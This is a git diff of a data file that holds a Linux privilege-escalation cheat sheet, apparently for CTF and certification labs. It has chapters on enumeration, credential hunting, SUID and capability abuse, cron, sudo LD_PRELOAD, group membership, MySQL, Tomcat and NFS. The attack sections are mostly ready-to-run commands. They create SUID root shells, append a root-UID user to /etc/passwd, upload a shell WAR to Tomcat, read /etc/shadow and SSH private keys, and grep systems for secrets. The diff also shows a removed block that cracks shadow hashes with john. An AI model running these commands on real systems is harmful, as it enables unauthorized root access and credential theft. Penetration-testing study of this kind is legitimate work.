@@ -66,7 +66,7 @@ lscpu`,
             },
             {
                 title: "Process enumeration",
-                description: "",
+                description: "Enumerate processes using ps or pspy32",
                 code: `# 1. Check processes running as root
 ps aux | grep "^root"
 
@@ -77,7 +77,7 @@ ps -ef --forest
 watch -n 1 "ps aux | grep root"
 
 # 4. Use pspy to monitor processes without root permissions
-./pspy64
+./pspy32
 
 #####
 # If you see any root/uid 0 processes running; take note of the files being executed. Are the files writeable to you? Are their any factors the script or process is running you can overwrite or modify?
@@ -89,7 +89,7 @@ watch -n 1 "ps aux | grep root"
             },
             {
                 title: "Essential enumeration scripts",
-                description: "",
+                description: "Important enumeration script that can lead to local privilege escalation",
                 code: `# Automated enumeration tools
 # 1. linpeas                
 ./linpeas_fat.sh -e
@@ -134,7 +134,11 @@ watch -n 1 "netstat -tulpn | grep LISTEN"`,
                 title: "Search for sensitive filenames, keywords and extensions",
                 description: "Search for sensitive files",
                 code: `# 1. search for credentials, starting from the current directory - print if a .git dir is found
-find ./ -type d -name .git 2>/dev/null -printf '.git directory found in "%h"\\n'; grep -rEniI --color=always --exclude-dir={.git,node_modules,vendor,dist,build,.venv,venv,__pycache__,.idea} --exclude={'*.min.js','*.map','*.lock','*.svg'} '(password|passwd|pwd|passphrase|db_(host|name|user|pass|port)|conn(ection)?(_?string)?|api[_-]?key|access[_-]?key|client[_-]?secret|private[_-]?key|secret|token|bearer|credentials?|auth|username|login)[[:space:]]*[:=]|[a-z][a-z0-9+.-]*://[^/[:space:]]+:[^@[:space:]]+@' ./ 2>/dev/null | cut -c1-200
+find ./ -type d -name .git 2>/dev/null -printf '.git directory found in "%h"\\\\n'; grep -rEniI --color=always --exclude-dir={.git,node_modules,vendor,dist,build,.venv,venv,__pycache__,.idea} --exclude={'*.min.js','*.map','*.lock','*.svg'} '(password|passwd|pwd|passphrase|db_(host|name|user|pass|port)|conn(ection)?(_?string)?|secret[_-]?access[_-]?key|access[_-]?key([_-]?id)?|api[_-]?key|app[_-]?key|secret[_-]?key|encryption[_-]?key|signing[_-]?(secret|key)|client[_-]?secret|private[_-]?key|auth[_-]?token|access[_-]?token|refresh[_-]?token|bearer|secret|token|credentials?|auth|username|login)([^[:alnum:][:space:]]?[[:space:]]*[:=]|[^[:alnum:][:space:]][[:space:]]*,)|[a-z][a-z0-9+.-]*://[^/[:space:]]+:[^@[:space:]]+@' ./ 2>/dev/null | cut -c1-200
+
+# try from the following directories atleast:
+/etc
+/var/www
 
 # 2. search for sensitive files
 find / \\( -path '/snap' -o -path '/snap/*' -o -path '/usr/bin' -o -path '/usr/bin/*' -o -path '/usr/lib' -o -path '/usr/lib/*' -o -path '/usr/share/ca-certificates' -o -path '/usr/share/ca-certificates/*' -o -path '/etc/ssl' -o -path '/etc/ssl/*' -o -path '/boot' -o -path '/boot/*' \\) -prune -o \\( -type f -o -type l \\) \\( -iname 'id_rsa' -o -iname 'id_dsa' -o -iname 'id_ecdsa' -o -iname 'id_ed25519' -o -iname '*.ppk' -o -iname 'authorized_keys' -o -iname 'known_hosts' -o -iname '*.pem' -o -iname '*.key' -o -iname '*.pfx' -o -iname '*.p12' -o -iname '*.pkcs12' -o -iname '*.jks' -o -iname '*.keystore' -o -iname '*.crt' -o -iname '*.kdbx' -o -iname '*.kdb' -o -iname '*.psafe3' -o -iname '*.agilekeychain' -o -iname '.env' -o -iname '.env.*' -o -iname '*.env' -o -iname 'wp-config.php' -o -iname 'config.php' -o -iname 'settings.py' -o -iname 'local_settings.py' -o -iname 'web.config' -o -iname 'application*.properties' -o -iname 'application*.yml' -o -iname 'secrets*.y*ml' -o -iname 'credentials*.y*ml' -o -iname '.netrc' -o -iname '.pgpass' -o -iname '.my.cnf' -o -iname '.git-credentials' -o -iname '.npmrc' -o -iname '.pypirc' -o -iname '.dockercfg' -o -iname 'config.json' -o -iname 'credentials' -o -iname 'kubeconfig' -o -iname '*.kubeconfig' -o -iname '.boto' -o -iname '*.ovpn' -o -iname '*.rdp' -o -iname '*.tfstate' -o -iname '*.tfstate.backup' -o -iname '*.tfvars' -o -iname 'vault-*' -o -iname '*history' -o -iname '.*_history' -o -iname 'shadow' -o -iname 'passwd' -o -iname '.htpasswd' -o -iname 'htpasswd' -o -iname '*.bak' -o -iname '*.old' -o -iname '*.orig' -o -iname '*.backup' -o -iname '*.sql' -o -iname '*.sqlite' -o -iname '*.sqlite3' -o -iname '*.db' -o -iname '*.dump' \\) -printf '%p\\n' 2>/dev/null
@@ -152,119 +156,25 @@ df -h | grep -v "tmpfs\\|proc\\|sysfs\\|devtmpfs\\|cgroup"`,
                 code_language: bash,
             },
             {
-                title: "Configuration files",
-                description: "",
-                code: `# 1A. Legacy password storage (older systems)
-cat /etc/passwd
-
-# 1B. Check shadow file access
-cat /etc/shadow
-
-# 1C. If readable, crack passwords:
-unshadow /etc/passwd /etc/shadow > unshadowed.txt
-john --wordlist=/usr/share/wordlists/rockyou.txt unshadowed.txt
-
-# 2. Database configuration files
-find /var/www/ -name "*config*" -type f 2>/dev/null
-find /var/ -name "settings.php" -type f 2>/dev/null # Drupal
-
-# 3. find all hidden files in a directory
-find /var/www/ -type f -name ".*" 2>/dev/null
-
-# 4. Web server configs - often contain database credentials
-find /etc/apache2/ -name "*.conf" -type f -exec grep -i -l "pass\\|db_passwd\\|dbpasswd\\|pwd" {} \\;
-find /etc/httpd/ -name "*.conf" -type f -exec grep -i -l "pass\\|db_passwd\\|dbpasswd\\|pwd" {} \\;
-find /etc/nginx/ -name "*.conf" -type f -exec grep -i -l "pass\\|db_passwd\\|dbpasswd\\|pwd" {} \\;
-
-# 5. SSH configuration
-cat /etc/ssh/sshd_config | grep -i "PermitRootLogin\\|PasswordAuthentication"
-
-# 6. Look for connection strings in code files
-grep -r --include="*.php" -l "connect\\|mysqli\\|getenv" /var/www/ 2>/dev/null
-grep -r --include="*.js" -l "api_key\\|apikey\\|password\\|passwd\\|pwd" /var/www/ 2>/dev/null`,
-                code_language: bash,
-            },
-            {
-                title: "Command history",
-                description: "",
-                code: `# 1. Check command history for credentials (in various shells)
-history
-cat ~/.*history
-
-# 2. Find all history files 
-find / -name "*_history" -type f 2>/dev/null
-
-# 3. One-liner to search all history files for passwords
-find / -name "*_history" -type f 2>/dev/null | xargs grep -i "password\\|pass\\|pwd"`,
-                code_language: bash,
-            },
-            {
-                title: "Recursive search",
-                description: "",
-                code: `# Two main things to note here when preforming this search. Make sure you change the string. So maybe you add passw, and then try password, pwd, creds, cred etc
-
-# The second high fidelity check is using usernames; so if you note some user who is a member of the docker or sudo group then you may want to desprately get their password and so I would use the commands below and search for them via username
-
-# 1. Search for files with "passw" in filename
-locate passw | more
-
-# 2. Deep search for password strings (use in critical directories only)
-grep --color=auto -R -i "passw" --color=always /etc/ 2>/dev/null
-grep --color=auto -R -i "passw" --color=always /var/www/ 2>/dev/null
-grep --color=auto -R -i "passw" --color=always /home/ 2>/dev/null
-grep --color=auto -R -i "passw" --color=always /opt/ 2>/dev/null
-grep --color=auto -R -i "passw" --color=always /mnt/ 2>/dev/null
-
-# 3. Catches: $password='value', password='value', password:"value", PASSWORD=value, etc.
-find /var/www /opt /etc /home -type f \\( -name "*.php" -o -name "*.conf" -o -name "*.config" -o -name "*.ini" -o -name "*.xml" -o -name "*.json" -o -name "*.yml" \\) 2>/dev/null | xargs grep -E "(password|passwd|pwd|pass)[[:space:]]*[=:][[:space:]]*['\\"][^'\\"]+['\\"]" 2>/dev/null
-
-# 4. Find files containing password strings (less noisy)
-find /etc -type f -exec grep -l "password" {} \\; 2>/dev/null
-
-# 5. Find world-readable configuration files
-find /etc -type f -perm -o=r -name "*.conf" 2>/dev/null
-
-# 6. Search for password in files modified in the last 7 days
-find / -type f -mtime -7 -readable -exec grep -l -i "password" {} \\; 2>/dev/null
-
-# 7. Find logs that might contain sensitive info
-find /var/log -type f -name "*.log" -readable -exec grep -l -i "password\\|login\\|credential" {} \\; 2>/dev/null
-
-# 8. Find hidden directories that may have credentials
-find / -type d -name ".*" -ls 2>/dev/null | grep -v "^\\.\\.$"
-
-# 9. Search for interesting strings in all files (be cautious, produces a lot of output)
-grep -l -i "password\\|passw\\|pwd\\|db_passwd\\|dbpasswd" $(find / -readable -type f 2>/dev/null)
-`,
-                code_language: bash,
-            },
-            {
-                title: "Find ssh keys",
-                description: "Find ssh keys",
-                code: `# 1. Find SSH authorized keys and private keys
-find / -name authorized_keys 2> /dev/null
-
-# 2. Find private SSH keys
-find / -name id_* 2> /dev/null`,
-                code_language: bash,
-            },
-            {
                 title: "Mail Content",
-                description: "",
-                code: `# 1. read out the mail content - with SMTP enabled this is a must!
+                description: "Check if ",
+                code: `# 1. read out the mail content - with SMTP (port 25) enabled this is a must!
 cat /var/mail/$(whoami)
 cat /var/spool/mail/$(whoami)`,
-                code_language: bash,
-            },
+                code_language:
+                bash,
+            }
+            ,
         ]
     },
     {
         chapter: "3. SUID/SGID Binary exploitation & getcap",
-        checks: [
-            {
-                title: "Finding SUID/ SGID binaries",
-                description: "List all SUID and SGID binaries on the system",
-                code: `# 1. list all SUID binaries (User execution rights)
+        checks:
+            [
+                {
+                    title: "Finding SUID/ SGID binaries",
+                    description: "List all SUID and SGID binaries on the system",
+                    code: `# 1. list all SUID binaries (User execution rights)
 find / -perm -4000 -type f -printf '%T+ %p\\n' 2>/dev/null | sort -r
 
 # 2. list all SGID binaries (Group execution rights)
@@ -278,12 +188,12 @@ find / -perm -2000 -type f -printf '%T+ %p\\n' 2>/dev/null | sort -r
 # - look for 'doas.conf'
 # - reference : https://exploit-notes.hdks.org/exploit/linux/privilege-escalation/doas/
 find / -iname doas.conf 2> /dev/null`,
-                code_language: bash,
-            },
-            {
-                title: "File capabilities exploitation",
-                description: "",
-                code: `# Linux capabilties are a granular way of providing elevated permissions to a file to allow it to do a specific action. For example a capability can allow a file to preform file reads as if they are root(meaning read any file)
+                    code_language: bash,
+                },
+                {
+                    title: "File capabilities exploitation",
+                    description: "",
+                    code: `# Linux capabilties are a granular way of providing elevated permissions to a file to allow it to do a specific action. For example a capability can allow a file to preform file reads as if they are root(meaning read any file)
 # 1. Find binaries with capabilities
 getcap -r / 2>/dev/null
 
@@ -304,14 +214,14 @@ getcap -r / 2>/dev/null
 /usr/bin/perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/bash";'
 
 # There are infinite potential avenues and thus its important if you encounter an unfimilar binary to look at the documentation or run -h or google the name of the binary with priv esc`,
-                code_language: bash,
-            },
-            {
-                title: "Shared object injection",
-                description: "",
-                code: `##### REQUIREMENTS:
+                    code_language: bash,
+                },
+                {
+                    title: "Shared object injection",
+                    description: "",
+                    code: `##### REQUIREMENTS:
 # A. SUID binary calls missing shared object (.so) file
-# B. Write access to the d irectory containing the missing .so file
+# B. Write access to the directory containing the missing .so file
                 
 # 1A. Find missing shared objects with strace
 strace /path/to/suid/binary 2>&1 | grep -i -E "open|access|no such file"
@@ -340,12 +250,12 @@ gcc -shared -fPIC -o /path/to/missing.so /tmp/evil.c
 
 # Execute with elevated privileges
 /tmp/rootbash -p`,
-                code_language: bash,
-            },
-            {
-                title: "One-liners to Hunt for Vulnerable SUID Binaries",
-                description: "",
-                code: `# 1. Find SUID programs calling system() function
+                    code_language: bash,
+                },
+                {
+                    title: "One-liners to Hunt for Vulnerable SUID Binaries",
+                    description: "",
+                    code: `# 1. Find SUID programs calling system() function
 for suid in $(find / -type f -perm -4000 2>/dev/null); do strings $suid | grep -i "system(" && echo "System call found in $suid"; done
 
 # 2. Find SUID programs importing insecure library functions
@@ -358,12 +268,12 @@ for suid in $(find / -type f -perm -4000 2>/dev/null); do strings $suid | grep -
 find / -type f -perm -4000
 
 # Check the strings in SUID binary, espcially if it looks custom and see if its calling other programs or executing files without full path`,
-                code_language: bash,
-            },
-            {
-                title: "Environment Variable Exploitation",
-                description: "",
-                code: `##### REQUIREMENTS:
+                    code_language: bash,
+                },
+                {
+                    title: "Environment Variable Exploitation",
+                    description: "",
+                    code: `##### REQUIREMENTS:
 # A. SUID binary makes relative calls to other programs
 # B. Control over PATH environment variable
 
@@ -392,12 +302,12 @@ chmod +x /tmp/program_name
 
 # 1G. Run with elevated privileges
 /tmp/rootbash -p`,
-                code_language: bash,
-            },
-            {
-                title: "Abusing Shell Features (Bash < 4.2-048)",
-                description: "",
-                code: `# 1. Verify bash version is vulnerable
+                    code_language: bash,
+                },
+                {
+                    title: "Abusing Shell Features (Bash < 4.2-048) & Bash debugging mode",
+                    description: "",
+                    code: `# 1. Verify bash version is vulnerable
 bash --version
 
 # 2. Create a bash function with absolute path
@@ -407,29 +317,32 @@ function /usr/sbin/service { /bin/bash -p; }
 export -f /usr/sbin/service
 
 # 4. Execute the SUID binary
-/usr/local/bin/suid-binary`,
-                code_language: bash,
-            },
-            {
-                title: "Abusing Bash Debugging Mode",
-                description: "",
-                code: `# For binaries that use system() or similar and run via bash
+/usr/local/bin/suid-binary
+
+##### BASH DEBUGGING MODE #####
+
+# For binaries that use system() or similar and run via bash
 env -i SHELLOPTS=xtrace PS4='$(cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash)' /usr/local/bin/suid-binary
 
 # Execute the rootbash
-/tmp/rootbash -p`,
-                code_language: bash,
-            },
-        ]
+/tmp/rootbash -p
+`,
+                    code_language: bash,
+                },
+            ]
     },
     {
         chapter: "4. Cron Job exploitation",
-        checks: [
-            {
-                title: "Enumeration",
-                description: "",
-                code: `# 1. Real-time monitoring of running processes
-./pspy64
+        checks:
+            [
+                {
+                    title: "Enumeration",
+                    description: "Enumerate the cron jobs and systemd timers",
+                    code: `# 1. list the timers, find service configs in /etc/systemd/system/
+systemctl list-timers
+                    
+# 2. Real-time monitoring of running processes
+./pspy32
 
 # Check configured cron jobs
 crontab -l
@@ -439,8 +352,7 @@ ls -al /etc/cron*
 cat /etc/crontab
 find /etc/cron* -type f -readable 2>/dev/null
 
-
-# 2. Check user crontabs
+# 3. Check user crontabs
 for user in $(cat /etc/passwd | cut -f1 -d':'); do echo "### Crontabs for $user ####"; crontab -u $user -l 2>/dev/null; done
 
 # Check systemd timers (newer alternative to cron)
@@ -448,14 +360,14 @@ systemctl list-timers --all
 find /etc/systemd/system -type f -name "*.timer" -ls 2>/dev/null
 find /usr/lib/systemd/system -type f -name "*.timer" -ls 2>/dev/null
 
-# 3. One-liner to find world-writable cron job targets
+# 4. One-liner to find world-writable cron job targets
 find $(cat /etc/crontab | grep -v "#" | grep -v "^$" | awk '{print $NF}' 2>/dev/null) -writable 2>/dev/null`,
-                code_language: bash,
-            },
-            {
-                title: "File Overwrite Attack",
-                description: "",
-                code: `##### REQUIREMENTS:
+                    code_language: bash,
+                },
+                {
+                    title: "File Overwrite Attack",
+                    description: "Example of a file overwrite attack",
+                    code: `##### REQUIREMENTS:
 # Cron job runs as root
 # Write access to the executed script/binary
 
@@ -470,12 +382,12 @@ chmod +x /path/to/overwritable/script
 # 3. Wait for cron job to execute, then run
 /tmp/rootbash -p
 `,
-                code_language: bash,
-            },
-            {
-                title: "PATH Variable Attack",
-                description: "",
-                code: `##### REQUIREMENTS:
+                    code_language: bash,
+                },
+                {
+                    title: "PATH Variable Attack",
+                    description: "Example of a path variable attack",
+                    code: `##### REQUIREMENTS:
 # A. Cron job runs as root
 # B. Cron job uses relative paths
 # C. Write access to a directory in the PATH
@@ -500,12 +412,12 @@ chmod +x /home/user/overwrite
 
 ##### END EXPLOITATION
 `,
-                code_language: bash,
-            },
-            {
-                title: "Wildcard Injection Attack",
-                description: "",
-                code: `##### REQUIREMENTS:
+                    code_language: bash,
+                },
+                {
+                    title: "Wildcard Injection Attack",
+                    description: "Example of a wildcard injection attack (e.g. with tar)",
+                    code: `##### REQUIREMENTS:
 # A. CRON jobs runs as root
 # B. Script uses wildcards (e.g., tar czf /backup.tar.gz *)
 
@@ -551,18 +463,18 @@ touch /home/user/-e sh\\ shell.sh
 # For chown
 touch /home/user/--reference=shell.sh
 `,
-                code_language: bash,
-            },
-            {
-                title: "Git cron privilege escalation",
-                description: "",
-                code: `##### REQUIREMENTS:
-# - Write access to a Git repository via restricted git-shell
-# - SSH key allowing push access
-# - Root-owned cronjob executing a script from the repository
+                    code_language: bash,
+                },
+                {
+                    title: "Git cron privilege escalation",
+                    description: "git cron privesc example",
+                    code: `##### REQUIREMENTS:
+- Write access to a Git repository via restricted git-shell
+- SSH key allowing push access
+- Root-owned cronjob executing a script from the repository
 
 ##### REFERENCE:
-# - PG-practice box: hunit
+- PG-practice box: hunit
 
 ##### DESCRIPTION:
 A low-privileged user can push changes to a Git repository that is trusted and executed by a root cronjob. Modified scripts are executed as root, leading to privilege escalation.
@@ -585,28 +497,29 @@ GIT_SSH_COMMAND='ssh -i git_rsa -p 43022' git push origin HEAD
 /tmp/rootbash -p
 
 ##### END EXPLOITATION`,
-                code_language: bash,
-            }
-        ]
+                    code_language: bash,
+                }
+            ]
     },
     {
         chapter: "5. Service Exploitation & startup script",
-        checks: [
-            {
-                title: "List all Services and Processes",
-                description: "Use these commands to gather information about the operating system, CPU details, and running processes.",
-                code: `# 1. View active network connections with process names
+        checks:
+            [
+                {
+                    title: "List all Services and Processes",
+                    description: "Use these commands to gather information about the operating system, CPU details, and running processes.",
+                    code: `# 1. View active network connections with process names
 netstat -ntlp
 
 # 2. List all running services
 netstat -ano | grep -i listen
 `,
-                code_language: bash,
-            },
-            {
-                title: "Identifying Vulnerable Startup Scripts",
-                description: "",
-                code: `# 1. Check for startup scripts writable by the current user in various locations
+                    code_language: bash,
+                },
+                {
+                    title: "Identifying Vulnerable Startup Scripts",
+                    description: "",
+                    code: `# 1. Check for startup scripts writable by the current user in various locations
 find /etc/init.d -writable 2>/dev/null
 find /etc/rc.d -writable 2>/dev/null
 find /etc/rc.d/init.d -writable 2>/dev/null
@@ -624,12 +537,12 @@ find / -perm -u+s -type f -exec ls -la {} \\; 2>/dev/null | grep -E "\\/etc\\/(i
 
 # 4. Find service configurations that run as root
 grep -r "User=root\\|UID=0" /etc/systemd/system/ /usr/lib/systemd/system/ 2>/dev/null`,
-                code_language: bash,
-            },
-            {
-                title: "Script Modification Attack",
-                description: "",
-                code: `# 1. Backup original script (good practice)
+                    code_language: bash,
+                },
+                {
+                    title: "Script Modification Attack",
+                    description: "",
+                    code: `# 1. Backup original script (good practice)
 cp /etc/init.d/vulnerable_script /tmp/backup
 
 # OPTION 1: Replace or edit startup script directly
@@ -669,12 +582,12 @@ sudo systemctl start privesc.service
 
 # Post running rootbash to upgrade our shell fully
 python -c 'import os; os.setuid(0); os.setgid(0); os.system("/bin/bash")' #You can also use python3 with the same command if its present instead`,
-                code_language: bash,
-            },
-            {
-                title: "One-liners to Identify Service Vulnerabilities",
-                description: "",
-                code: `# 1. Find world-writable service configuration files
+                    code_language: bash,
+                },
+                {
+                    title: "One-liners to Identify Service Vulnerabilities",
+                    description: "",
+                    code: `# 1. Find world-writable service configuration files
 find /etc/systemd/system /lib/systemd/system -writable 2>/dev/null
 
 # 2. Check for processes running as root with open file descriptors to writable files
@@ -682,18 +595,18 @@ lsof -u root | grep REG | grep -v "mem" | grep -v "txt" | grep -v "cwd" | grep -
 
 # 3. Find scripts in PATH that are executed by root but writable by you
 for p in $(echo $PATH | tr ":" " "); do find $p -writable -type f 2>/dev/null; done`,
-                code_language: bash,
-            },
-
-        ]
+                    code_language: bash,
+                },
+            ]
     },
     {
         chapter: "6. File Permission Exploitation",
-        checks: [
-            {
-                title: "Find most recently Readable/Writable Files and Directories",
-                description: "",
-                code: `# 1. find the most recently edited/ created readable files
+        checks:
+            [
+                {
+                    title: "Find most recently Readable/Writable Files and Directories",
+                    description: "Utilize find to find writable and readable files, starting with the latest edited on top",
+                    code: `# 1. find the most recently edited/ created readable files
 find / -readable -type f -printf '%T+ %p\\n' 2>/dev/null | grep -Ev '\\.0000000000 |/(var|proc|run|sys|usr|boot)/' | sort -r
 
 # 2. find the most recently edited/ created writable files
@@ -703,19 +616,22 @@ find / -writable -type f -printf '%T+ %p\\n' 2>/dev/null | grep -Ev '\\.00000000
 find / -type d -maxdepth 5 -writable 2>/dev/null
 
 # 4. find writable files
-find / -type f -maxdepth 5 -writable 2>/dev/null`,
-                code_language: bash,
-            },
+find / -type f -maxdepth 5 -writable 2>/dev/null
 
-        ]
+# 5. use find to retrieve the last 10 directories created or modified, then print out the path they reside in
+find /etc -type d -printf '%T+ %p\\n' 2>/dev/null | sort -r | head -10`,
+                    code_language: bash,
+                },
+            ]
     },
     {
         chapter: "7. Group Membership Exploitation",
-        checks: [
-            {
-                title: "group membership exploitation",
-                description: "",
-                code: `# 1. Check your current groups
+        checks:
+            [
+                {
+                    title: "group membership exploitation",
+                    description: "When you are part of a group, checkout if you can escalate privileges",
+                    code: `# 1. Check your current groups
 id
 groups
 
@@ -736,23 +652,23 @@ for group in $(groups); do find / -type f -group $group -perm -u=x 2>/dev/null |
 # 5. Use stat to inspect file permissions by group
 stat /etc/passwd /etc/shadow /etc/group
 `,
-                code_language: bash,
-            },
-            {
-                title: "docker-group",
-                description: "",
-                code: `# 1. If you're in the docker group
+                    code_language: bash,
+                },
+                {
+                    title: "docker-group",
+                    description: "",
+                    code: `# 1. If you're in the docker group
 docker run -v /:/mnt -it alpine chroot /mnt sh
 # Now you have root access to the host filesystem
 
 # 2. Another method
 docker run -it --privileged --pid=host alpine nsenter -t 1 -m -u -n -i sh`,
-                code_language: bash,
-            },
-            {
-                title: "LXD/LXC Group",
-                description: "",
-                code: `# 1. On attacker machine, prepare an image
+                    code_language: bash,
+                },
+                {
+                    title: "LXD/LXC Group",
+                    description: "",
+                    code: `# 1. On attacker machine, prepare an image
 git clone https://github.com/saghul/lxd-alpine-builder.git
 cd lxd-alpine-builder
 ./build-alpine
@@ -765,12 +681,12 @@ lxc config device add privesc mydevice disk source=/ path=/mnt/root recursive=tr
 lxc start privesc
 lxc exec privesc /bin/sh
 cd /mnt/root`,
-                code_language: bash,
-            },
-            {
-                title: "Disk/DiskAdmin Group",
-                description: "If you're in the disk group, you have raw access to disks",
-                code: `##### REFERENCE:
+                    code_language: bash,
+                },
+                {
+                    title: "Disk/DiskAdmin Group",
+                    description: "If you're in the disk group, you have raw access to disks",
+                    code: `##### REFERENCE:
 # https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/interesting-groups-linux-pe/index.html?highlight=disk%20group#disk-group
                 
 # 1. list which disks are present
@@ -785,34 +701,34 @@ debugfs: cd /root
 debugfs: ls
 debugfs: cat /root/.ssh/id_rsa
 debugfs: cat /etc/shadow`,
-                code_language: bash,
-            },
-            {
-                title: "Video Group",
-                description: "",
-                code: `# 1. Members of the video group can access GPU memory, which may contain sensitive data
+                    code_language: bash,
+                },
+                {
+                    title: "Video Group",
+                    description: "",
+                    code: `# 1. Members of the video group can access GPU memory, which may contain sensitive data
 cat /dev/fb0 > /tmp/screen.raw
 
 # 2. Analyze the raw framebuffer data
 
 # 3. Also access HDMI/display info that may contain sensitive data
 cat /sys/class/graphics/fb*/virtual_size`,
-                code_language: bash,
-            },
-            {
-                title: "ADM Group",
-                description: "",
-                code: `# 1. Members of adm can read log files, which may contain sensitive information
+                    code_language: bash,
+                },
+                {
+                    title: "ADM Group",
+                    description: "",
+                    code: `# 1. Members of adm can read log files, which may contain sensitive information
 find /var/log -type f -readable -exec grep -i -E "password|pass|pwd|user|login" {} \\;
 
 # 2. Look for sudo password entries
 grep -i "sudo" /var/log/auth.log`,
-                code_language: bash,
-            },
-            {
-                title: "Shadow Group",
-                description: "",
-                code: `# 1. If you're in the shadow group
+                    code_language: bash,
+                },
+                {
+                    title: "Shadow Group",
+                    description: "",
+                    code: `# 1. If you're in the shadow group
 cat /etc/shadow
 
 # 2. Create a new /etc/passwd entry with root UID/GID but a password you know
@@ -822,17 +738,18 @@ openssl passwd -1 -salt xyz newpassword
 grep -q '^tempUserG:' /etc/passwd || echo "tempUserG:$(openssl passwd -1 DiffPword951):0:0::/root:/bin/bash" >> /etc/passwd
 
 # 3. Add new user with hash or modify root's hash `,
-                code_language: bash,
-            },
-        ]
+                    code_language: bash,
+                },
+            ]
     },
     {
         chapter: "8. SUDO exploitation",
-        checks: [
-            {
-                title: "General Enumeration",
-                description: "",
-                code: `# 1. Check sudo permissions
+        checks:
+            [
+                {
+                    title: "General Enumeration",
+                    description: "",
+                    code: `# 1. Check sudo permissions
 sudo -l
 
 # 2. Check recent sudo usage
@@ -840,12 +757,12 @@ cat /var/log/auth.log | grep sudo
 
 # 3. Check sudo version for vulnerabilities
 sudo -V`,
-                code_language: bash,
-            },
-            {
-                title: "Abusing a sudo binary",
-                description: "",
-                code: `# 1. check if the binary is known in gtfobins
+                    code_language: bash,
+                },
+                {
+                    title: "Abusing a sudo binary",
+                    description: "",
+                    code: `# 1. check if the binary is known in gtfobins
 https://gtfobins.org/
                 
 # 2. if it is a custom binary:
@@ -856,22 +773,22 @@ https://gtfobins.org/
 #   - Overwrite the binary;
 #   - Overwrite the folder before the binaryl
 #   - Load a malicious config (.e.g. : the binary 'needrestart' utilizes a 'perl' config file)`,
-                code_language: bash,
-            },
-            {
-                title: "SUDO configuration analysis",
-                description: "",
-                code: `# 1. Check sudoers file (may require privileges)
+                    code_language: bash,
+                },
+                {
+                    title: "SUDO configuration analysis",
+                    description: "",
+                    code: `# 1. Check sudoers file (may require privileges)
 cat /etc/sudoers
 
 # 2. Check for any custom sudo configurations
 find /etc/sudoers.d/ -type f -exec cat {} \\; 2>/dev/null`,
-                code_language: bash,
-            },
-            {
-                title: "LD_PRELOAD Exploitation",
-                description: "",
-                code: `##### REQUIREMENTS:
+                    code_language: bash,
+                },
+                {
+                    title: "LD_PRELOAD Exploitation",
+                    description: "",
+                    code: `##### REQUIREMENTS:
 # env_keep+=LD_PRELOAD in sudoers
 # At least one binary executable via sudo
 # Real UID must equal effective UID (LD_PRELOAD is ignored otherwise)
@@ -919,17 +836,18 @@ gcc -fPIC -shared -nostartfiles -o /tmp/preload.so /tmp/preload.c
 sudo LD_PRELOAD=/tmp/preload.so <allowed_command>
 /tmp/rootbash -p
 `,
-                code_language: bash,
-            },
-        ]
+                    code_language: bash,
+                },
+            ]
     },
     {
         chapter: "9. Service Exploitation (MySQL, Apache, etc.)",
-        checks: [
-            {
-                title: "MySQL Exploitation",
-                description: "",
-                code: `# 1. Check if MySQL runs as root
+        checks:
+            [
+                {
+                    title: "MySQL Exploitation",
+                    description: "",
+                    code: `# 1. Check if MySQL runs as root
 ps aux | grep mysql | grep root
 
 # 2. Check MySQL version
@@ -956,12 +874,12 @@ mysql> exit
 
 # 6. Execute the SUID shell
 /tmp/rootbash -p`,
-                code_language: bash,
-            },
-            {
-                title: "Apache Exploitation",
-                description: "",
-                code: `# 1. Check if Apache runs as root
+                    code_language: bash,
+                },
+                {
+                    title: "Apache Exploitation",
+                    description: "",
+                    code: `# 1. Check if Apache runs as root
 ps aux | grep apache | grep root
 
 # 2. Access Apache configuration
@@ -974,12 +892,12 @@ find /usr/lib/httpd -perm -u+s 2>/dev/null
 
 # 4. Looking for scripts with credentials
 grep -r "password\\|user\\|pass" /var/www/ 2>/dev/null`,
-                code_language: bash,
-            },
-            {
-                title: "Tomcat Manager Exploitation",
-                description: "",
-                code: `# 1. Check if Tomcat Manager is accessible and for default credentials
+                    code_language: bash,
+                },
+                {
+                    title: "Tomcat Manager Exploitation",
+                    description: "",
+                    code: `# 1. Check if Tomcat Manager is accessible and for default credentials
 curl -s http://localhost:8080/manager/html | grep "username"
 
 # 2. Check for credentials in configuration files
@@ -995,17 +913,18 @@ curl -v -u 'tomcat:password' -T shell.war 'http://localhost:8080/manager/text/de
 
 # Access the uploaded shell
 curl http://localhost:8080/shell/`,
-                code_language: bash,
-            },
-        ]
+                    code_language: bash,
+                },
+            ]
     },
     {
         chapter: "10. Kernel exploit, NFS root squashing",
-        checks: [
-            {
-                title: "Kernel exploits",
-                description: "Compiling and running kernel exploits",
-                code: `# 1. run the script lse.sh to check for vulnerable kernel versions (wait for the end)
+        checks:
+            [
+                {
+                    title: "Kernel exploits",
+                    description: "Compiling and running kernel exploits",
+                    code: `# 1. run the script lse.sh to check for vulnerable kernel versions (wait for the end)
 ./lse.sh
 
 # 2. compiling and running exploits:
@@ -1014,12 +933,12 @@ i686-linux-gnu-gcc uncompiled.c -o exploit -w -Wno-error -Wno-implicit-function-
 
 # from attacker to 64-bit systems
 gcc uncompiled.c -o exploit -w -Wno-error -Wno-implicit-function-declaration -Wno-int-conversion -static`,
-                code_language: bash,
-            },
-            {
-                title: "NFS root squashing",
-                description: "",
-                code: `# Understanding NFS and Root Squashing
+                    code_language: bash,
+                },
+                {
+                    title: "NFS root squashing",
+                    description: "",
+                    code: `# Understanding NFS and Root Squashing
 # A. Network File System (NFS) allows remote systems to mount directories over a network
 # B. Root squashing is a security feature that prevents remote root users from having root privileges on mounted shares
 # C. When the no_root_squash option is set on an NFS share, a remote root user can create files with root ownership
@@ -1093,27 +1012,28 @@ cp /shared/directory/passwd /etc/passwd
 
 # CAUTION: If you get "file or directory not found" but can cat the file, you may be running a 64-bit executable on a 32-bit system (or vice versa).
 `,
-                code_language: bash,
-            },
-        ]
+                    code_language: bash,
+                },
+            ]
     },
     {
         chapter: "11. Quick search flags, persistence",
-        checks: [
-            {
-                title: "Quick search flags",
-                description: "Quickly search for the flags within a CTF environment",
-                code: `# 1. search for the files 'local.txt' and 'proof.txt' (Offsec)
+        checks:
+            [
+                {
+                    title: "Quick search flags",
+                    description: "Quickly search for the flags within a CTF environment",
+                    code: `# 1. search for the files 'local.txt' and 'proof.txt' (Offsec)
